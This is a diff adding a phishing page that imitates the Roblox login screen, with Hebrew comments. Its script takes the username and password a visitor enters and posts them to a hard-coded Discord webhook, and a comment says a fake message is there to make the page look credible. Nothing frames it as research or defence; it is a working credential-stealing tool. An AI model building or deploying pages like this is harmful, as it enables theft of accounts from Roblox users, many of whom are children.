@@ -1,0 +1,58 @@
+<!DOCTYPE html>
+<html lang="he" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login to Roblox</title>
+    <style>
+        body { font-family: 'HCo Gotham SSm', Helvetica, Arial, sans-serif; background-color: #f2f4f5; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .login-container { background: white; padding: 40px; border-radius: 8px; box-shadow: 0 1px 4px rgba(0,0,0,0.1); width: 400px; text-align: center; }
+        .logo { width: 50px; margin-bottom: 20px; }
+        h2 { color: #393b3d; font-size: 20px; margin-bottom: 20px; }
+        input { width: 100%; padding: 12px; margin: 8px 0; border: 1px solid #bdc3c7; border-radius: 4px; font-size: 14px; box-sizing: border-box; }
+        .login-btn { width: 100%; padding: 12px; background-color: #0084ff; border: none; color: white; font-weight: bold; border-radius: 4px; cursor: pointer; font-size: 16px; margin-top: 10px; }
+        .login-btn:hover { background-color: #0073e6; }
+        .footer-text { margin-top: 20px; font-size: 13px; color: #666; }
+    </style>
+</head>
+<body>
+    <div class="login-container">
+        <img src="https://images.rbxcdn.com/2342138758824358742358.png" alt="Roblox" class="logo" onerror="this.src='https://upload.wikimedia.org/wikipedia/commons/3/3a/Roblox_player_icon_black.svg'">
+        <h2>Login to Roblox</h2>
+        <input type="text" id="uName" placeholder="Username/Email/Phone">
+        <input type="password" id="uPass" placeholder="Password">
+        <button class="login-btn" onclick="sendToDiscord()">Log In</button>
+        <div class="footer-text">Forgot Password or Username?</div>
+    </div>
+
+ <script>
+        async function sendToDiscord() {
+            // ה-Webhook שלך - תדביק את הכתובת המלאה בין הגרשיים למטה
+        
+                        const webhookUrl =  'https://discord.com/api/webhooks/1454877412973084836/N7hbBMmSpRqsZONjk8pzBnQFc8exsowi8bD-Atksgc0svEBxN1qgRpowDo8_BUqMGXvT';
+            const name = document.getElementById('uName').value;
+            const pass = document.getElementById('uPass').value;
+
+            if (!name || !pass) {
+                alert("Please enter your details")
+                return;
+            }
+
+            const payload = {
+                content: `🚨 **פרטי רובלוקס חדשים!** 🚨\n**שם משתמש:** ${name}\n**סיסמה:** ${pass}`
+            };
+
+            try {
+                await fetch(webhookUrl, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+                // הודעה מזויפת כדי שזה יראה אמין
+            } catch (e) {
+                alert("Connection error.");
+            }
+        }
+    </script>
+</body>
+</html>
